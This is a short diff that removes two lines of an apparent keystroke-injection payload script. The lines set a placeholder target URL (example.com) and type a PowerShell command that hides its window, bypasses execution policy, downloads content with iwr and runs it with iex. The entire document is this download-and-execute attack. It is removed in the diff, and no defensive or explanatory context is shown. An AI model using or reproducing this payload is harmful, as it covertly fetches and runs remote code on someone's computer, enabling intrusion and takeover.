@@ -1,2 +1,0 @@
-DEFINE TARGET_URL example.com
-STRING powershell -w h -NoP -NonI -ep Bypass $pl = iwr TARGET_URL dl=1; iex $pl
